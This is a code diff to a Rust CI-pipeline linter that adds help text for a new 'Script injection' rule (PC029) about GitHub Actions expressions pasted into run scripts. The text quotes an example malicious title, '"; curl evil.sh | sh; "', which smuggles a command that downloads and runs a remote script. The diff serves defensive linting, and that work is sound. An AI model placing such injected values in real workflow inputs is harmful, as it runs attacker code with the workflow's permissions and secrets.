@@ -473,6 +473,17 @@ fn explain_rule(code: &str) {
              checked. For local includes fix the path; for remote ones make sure the address works \
              in your runner and consider 'allow_failure' for resilience.",
         ),
+        (
+            rule_codes::SCRIPT_INJECTION,
+            "Script injection",
+            "A '${{ ... }}' expression that an outsider controls (a pull request or issue title or \
+             body, a branch name, a commit message, a comment) is written straight into a 'run:' \
+             script or a github-script 'script:'. The value is pasted into the script text before \
+             it runs, so a crafted title like \"; curl evil.sh | sh; \" runs commands with the \
+             workflow's permissions and secrets. Pass the value through an environment variable \
+             ('env: TITLE: ${{ ... }}' and use \"$TITLE\" in the script), which the shell reads as \
+             data. Exact rule; turn it off with `PC029: off` in .pipecheckerrc.yml.",
+        ),
     ];
 
     let upper = code.to_uppercase();
@@ -484,7 +495,7 @@ fn explain_rule(code: &str) {
         }
         None => {
             eprintln!("Unknown rule code: '{}'", code);
-            eprintln!("Known codes: PC001-PC028 (PC024 is retired)");
+            eprintln!("Known codes: PC001-PC029 (PC024 is retired)");
             process::exit(1);
         }
     }
